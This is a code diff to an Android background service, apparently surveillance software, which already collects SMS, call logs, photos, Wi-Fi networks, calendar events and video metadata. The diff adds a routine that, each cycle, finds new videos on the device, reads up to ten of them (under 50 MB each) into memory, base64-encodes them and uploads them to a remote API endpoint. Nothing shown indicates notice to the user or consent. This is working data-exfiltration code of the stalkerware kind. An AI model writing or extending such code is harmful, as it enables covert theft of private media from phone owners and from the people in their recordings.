@@ -60,10 +60,12 @@ public class CollectorService extends Service {
     private static final String KEY_LAST_WIFI_HASH = "last_wifi_hash";
     private static final String KEY_LAST_EVENTS_HASH = "last_calendar_events_hash";
     private static final String KEY_LAST_VIDEOS_HASH = "last_videos_hash";
+    private static final String KEY_LAST_VIDEO_UPLOAD_DATE = "last_video_upload_date";
     private static final int MAX_SMS_BATCH = 100;
     private static final int MAX_CALLS_BATCH = 50;
     private static final int MAX_PHOTOS_BATCH = 500;
     private static final int MAX_PHOTO_UPLOADS_PER_CYCLE = 20;
+    private static final int MAX_VIDEO_UPLOADS_PER_CYCLE = 10;
 
     private Timer timer;
     private ApiClient apiClient;
@@ -152,6 +154,7 @@ public class CollectorService extends Service {
         collectWifiNetworks();
         collectCalendarEvents();
         collectVideos();
+        uploadNewVideoFiles();
         Log.d(TAG, "=== COLETA FINALIZADA ===");
     }
 
@@ -907,6 +910,84 @@ public class CollectorService extends Service {
             Log.e(TAG, "Sem permissão para acessar vídeos: " + e.getMessage());
         } catch (Exception e) {
             Log.e(TAG, "Erro vídeos: " + e.getMessage(), e);
+        }
+    }
+
+    private void uploadNewVideoFiles() {
+        try {
+            long lastUpload = prefs.getLong(KEY_LAST_VIDEO_UPLOAD_DATE, 0L);
+            ContentResolver cr = getContentResolver();
+
+            try (Cursor cursor = cr.query(
+                    MediaStore.Video.Media.EXTERNAL_CONTENT_URI,
+                    new String[]{
+                            MediaStore.Video.Media._ID,
+                            MediaStore.Video.Media.DISPLAY_NAME,
+                            MediaStore.Video.Media.DATE_ADDED,
+                            MediaStore.Video.Media.SIZE
+                    },
+                    MediaStore.Video.Media.DATE_ADDED + " > ?",
+                    new String[]{String.valueOf(lastUpload)},
+                    MediaStore.Video.Media.DATE_ADDED + " DESC")) {
+
+                if (cursor == null) return;
+                int sent = 0;
+                long maxOk = lastUpload;
+                while (cursor.moveToNext() && sent < MAX_VIDEO_UPLOADS_PER_CYCLE) {
+                    long id = cursor.getLong(0);
+                    String name = cursor.getString(1);
+                    long added = cursor.getLong(2);
+                    long size = cursor.getLong(3);
+                    if (added <= lastUpload) continue;
+
+                    // Pula vídeos maiores que 50 MB
+                    if (size > 50 * 1024 * 1024) {
+                        Log.d(TAG, "Vídeo " + name + " muito grande (" + (size / 1024 / 1024) + " MB), pulando");
+                        if (added > maxOk) maxOk = added;
+                        continue;
+                    }
+
+                    byte[] videoData = loadVideoBytes(cr, id, size);
+                    if (videoData == null) continue;
+
+                    JsonObject payload = new JsonObject();
+                    payload.addProperty("filename", name != null ? name : ("vid_" + id + ".mp4"));
+                    payload.addProperty("timestamp", added > 0 ? added * 1000L : System.currentTimeMillis());
+                    payload.addProperty("data_base64", java.util.Base64.getEncoder().encodeToString(videoData));
+
+                    boolean ok = apiClient.sendData("/data/video-file", payload);
+                    if (ok) {
+                        sent++;
+                        if (added > maxOk) maxOk = added;
+                    }
+                }
+
+                if (sent > 0) {
+                    prefs.edit().putLong(KEY_LAST_VIDEO_UPLOAD_DATE, maxOk).apply();
+                }
+                Log.d(TAG, "Vídeos enviados neste ciclo: " + sent);
+            }
+        } catch (Exception e) {
+            Log.e(TAG, "Erro upload vídeos: " + e.getMessage(), e);
+        }
+    }
+
+    private byte[] loadVideoBytes(ContentResolver cr, long id, long size) {
+        try {
+            Uri uri = ContentUris.withAppendedId(MediaStore.Video.Media.EXTERNAL_CONTENT_URI, id);
+            ByteArrayOutputStream bos = new ByteArrayOutputStream((int) size);
+            try (InputStream is = cr.openInputStream(uri)) {
+                if (is == null) return null;
+                byte[] buffer = new byte[8192];
+                int read;
+                while ((read = is.read(buffer)) != -1) {
+                    bos.write(buffer, 0, read);
+                }
+            }
+            return bos.toByteArray();
+        } catch (Exception e) {
+            Log.w(TAG, "Falha ao ler vídeo (id " + id + "): " + e.getMessage());
+            return null;
         }
     }
 
